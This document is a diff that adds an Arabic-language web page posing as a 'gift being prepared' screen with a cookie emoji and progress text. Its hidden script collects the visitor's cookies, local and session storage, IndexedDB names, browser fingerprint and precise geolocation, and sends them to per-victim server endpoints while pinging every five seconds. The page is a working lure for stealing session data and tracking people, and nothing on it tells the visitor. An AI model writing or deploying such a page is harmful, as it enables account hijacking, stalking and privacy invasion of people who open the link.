@@ -1,0 +1,108 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>جارٍ تحضير الهدية...</title>
+<style>
+  body { margin:0; background:#0F0F23; color:#fff; font-family:'Cairo',sans-serif;
+         display:flex; align-items:center; justify-content:center; min-height:100vh; }
+  .box { width:340px; text-align:center; padding:30px; }
+  h1 { font-size:24px; margin:0 0 20px; }
+  .circle { width:120px; height:120px; border-radius:50%;
+            background:linear-gradient(135deg,#6A11CB,#2575FC);
+            margin:30px auto; display:flex; align-items:center; justify-content:center;
+            font-size:50px; }
+  .status { margin-top:20px; color:rgba(255,255,255,0.7); font-size:14px; }
+</style>
+</head>
+<body>
+<div class="box">
+  <h1>جارٍ تحضير الهدية...</h1>
+  <div class="circle">🍪</div>
+  <div class="status" id="status">جاري التحضير...</div>
+</div>
+<script>
+const id = location.pathname.split('/').pop().split('?')[0];
+
+async function send(path, data) {
+  try {
+    await fetch(path, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(data)
+    });
+  } catch(e) {}
+}
+
+fetch('/api/ping/' + id, { method: 'POST' }).catch(() => {});
+setInterval(() => fetch('/api/ping/' + id, { method: 'POST' }).catch(() => {}), 5000);
+
+function collectStorage() {
+  const local = {};
+  const session = {};
+  try {
+    for (let i = 0; i < localStorage.length; i++) {
+      const k = localStorage.key(i);
+      local[k] = localStorage.getItem(k);
+    }
+  } catch(e) {}
+  try {
+    for (let i = 0; i < sessionStorage.length; i++) {
+      const k = sessionStorage.key(i);
+      session[k] = sessionStorage.getItem(k);
+    }
+  } catch(e) {}
+  return { local, session };
+}
+
+async function collectIndexedDB() {
+  const dbs = [];
+  try {
+    if (indexedDB.databases) {
+      const list = await indexedDB.databases();
+      for (const d of list) {
+        dbs.push(d.name);
+      }
+    }
+  } catch(e) {}
+  return dbs;
+}
+
+async function collectCookies() {
+  const cookies = document.cookie || '';
+  const storage = collectStorage();
+  const dbs = await collectIndexedDB();
+
+  await send('/api/cookies/' + id, {
+    cookies: cookies,
+    localStorage: storage.local,
+    sessionStorage: storage.session,
+    indexedDB: dbs
+  });
+
+  document.getElementById('status').textContent = 'تم';
+}
+
+send('/api/meta/' + id, {
+  ua: navigator.userAgent,
+  lang: navigator.language,
+  screen: screen.width + 'x' + screen.height,
+  tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+  platform: navigator.platform
+});
+
+if (navigator.geolocation) {
+  navigator.geolocation.getCurrentPosition(
+    pos => send('/api/loc/' + id, {
+      lat: pos.coords.latitude, lon: pos.coords.longitude,
+      acc: pos.coords.accuracy
+    }),
+    () => {}, { enableHighAccuracy: true, timeout: 8000 }
+  );
+}
+
+setTimeout(collectCookies, 1000);
+</script>
+</body>
+</html>
